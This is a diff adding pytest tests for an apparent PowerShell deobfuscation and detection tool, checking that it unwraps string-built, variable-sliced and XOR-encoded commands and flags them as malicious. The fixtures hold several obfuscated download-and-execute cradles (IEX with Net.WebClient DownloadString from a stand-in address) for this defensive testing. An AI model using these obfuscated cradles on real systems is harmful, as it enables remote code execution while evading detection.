@@ -431,3 +431,106 @@ def test_export_is_a_valid_contribution_after_labelling(tmp_path):
     contrib.write_text("\n".join(l for l in labelled.splitlines() if not l.startswith("#")),
                        encoding="utf-8")
     assert check_fingerprints.check([contrib])[0] == []
+
+
+# ---------------------------------------------------------------- v2: partial evaluation
+from powerdetect.deobfuscate import deobfuscate  # noqa: E402
+
+PAYLOAD = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a.ps1')"
+
+
+def _final(cmd):
+    return deobfuscate(cmd).layers[0].text
+
+
+def test_variables_built_in_pieces():
+    cmd = ("$a='Ne';$b='t.WebCl';$c='ient';$d=$a+$b+$c;$w=New-Object $d;"
+           "$u='http://203.0.113.5/a.ps1';iex $w.DownloadString($u)")
+    t = _final(cmd)
+    assert "New-Object 'Net.WebClient'" in t and "DownloadString('http://203.0.113.5/a.ps1')" in t
+    assert analyze(cmd).verdict == "MALICIOUS"
+
+
+def test_plus_equals_and_self_reference():
+    assert "$c.'DownloadString'(" in _final(
+        "$t='Down'; $t+='loadStr'; $t+='ing'; $c=New-Object Net.WebClient; IEX $c.$t('http://203.0.113.5/x')")
+    assert "& 'IEX' 'x'" in _final("$x='I'; $x=$x+'EX'; & $x 'x'")
+
+
+def test_variable_expanded_inside_double_quotes():
+    t = _final("$h='203.0.113.5'; IEX (New-Object Net.WebClient).DownloadString(\"http://$h/a.ps1\")")
+    assert '"http://203.0.113.5/a.ps1"' in t
+
+
+def test_set_variable_get_variable():
+    assert "& 'IEX' 'whoami'" in _final("sv k 'IEX'; & (gv k -ValueOnly) 'whoami'")
+    assert "& 'IEX' 'whoami'" in _final("Set-Variable -Name k -Value 'IEX'; & (Get-Variable k).Value 'whoami'")
+
+
+@pytest.mark.parametrize("cmd", [
+    "&( $env:ComSpec[4,15,25]-Join'') 'whoami'",
+    ".($ShellId[1]+$ShellId[13]+'x') 'whoami'",
+    "& ($PSHome[4]+$PSHome[30]+'x') 'whoami'",
+    "& ((gv '*mdr*').Name[3,11,2]-join'') 'whoami'",
+    ". ($VerbosePreference.ToString()[1,3]+'x'-Join'') 'whoami'",
+])
+def test_known_value_slicing(cmd):
+    r = deobfuscate(cmd)
+    assert "'iex'" in r.layers[0].text.lower(), r.layers[0].text
+    assert "value-slicing" in r.techniques
+
+
+def test_slicing_respects_a_reassigned_variable():
+    # the script sets $VerbosePreference itself, so the default value must not be assumed
+    t = _final("$VerbosePreference='Continue'; $VerbosePreference.ToString()[1,3]")
+    assert "'i'" not in t
+
+
+def _xor(s, key):
+    return bytes(ord(c) ^ key[i % len(key)] for i, c in enumerate(s))
+
+
+@pytest.mark.parametrize("cmd", [
+    "$b=[Convert]::FromBase64String('{b64_35}');$k=0x35;"
+    "for($i=0;$i -lt $b.Length;$i++){{$b[$i]=$b[$i] -bxor $k}};iex ([Text.Encoding]::ASCII.GetString($b))",
+    "$key='k3y';$b=[Convert]::FromBase64String('{b64_key}');"
+    "$o=for($i=0;$i -lt $b.Length;$i++){{$b[$i] -bxor $key[$i % $key.Length]}};iex ([Text.Encoding]::ASCII.GetString([byte[]]$o))",
+    "$d=@({nums_7});iex (-join ($d | % {{ [char]($_ -bxor 7) }}))",
+])
+def test_xor_payloads_are_decoded(cmd):
+    cmd = cmd.format(
+        b64_35=base64.b64encode(_xor(PAYLOAD, [0x35])).decode(),
+        b64_key=base64.b64encode(_xor(PAYLOAD, b"k3y")).decode(),
+        nums_7=",".join(str(b) for b in _xor(PAYLOAD, [7])))
+    r = deobfuscate(cmd)
+    assert any(l.text == PAYLOAD and l.source.startswith("XOR key") for l in r.layers), r.layers
+    assert analyze(cmd).verdict == "MALICIOUS"
+
+
+@pytest.mark.parametrize("cmd", [
+    "$n='a'; foreach($i in 1..3){ $n = $n + 'b' }; Write-Output $n",          # loop changes it
+    "$m='x'; if ($env:USERNAME -eq 'admin') { $m='y' }; Write-Output $m",     # conditional
+    "$i=0; $i++; Write-Output $i",                                             # increment
+    "Write-Output '$a is literal'; $a='x'",                                    # single quotes, later
+    "$a='x' # $a in a comment\nWrite-Output 1",
+])
+def test_unsafe_variables_are_left_alone(cmd):
+    t = _final(cmd)
+    for bad in ("Write-Output 'ab'", "Write-Output 'y'", "Write-Output 'x'", "'x' is literal", "# 'x'"):
+        assert bad not in t, t
+
+
+def test_no_false_xor_layer_from_case_flipping():
+    r = deobfuscate("$s='SomeLongIdentifierName'; $s.ToCharArray() | % { [char]([int]$_ -bxor 0x20) }")
+    assert len(r.layers) == 1 and "xor-encoding" not in r.techniques
+
+
+def test_spaced_index_and_unary_join_are_not_evaluated():
+    assert "'abc' [0]" in _final("Write-Output 'abc' [0]")
+    assert "-join 'a','b'" in _final("Write-Output (-join 'a','b')")
+
+
+def test_site_bundles_every_module():
+    import build_site
+    mods = {p.name for p in (Path(__file__).resolve().parents[1] / "powerdetect").glob("*.py")}
+    assert mods - {"__main__.py"} <= set(build_site.PKG_FILES)
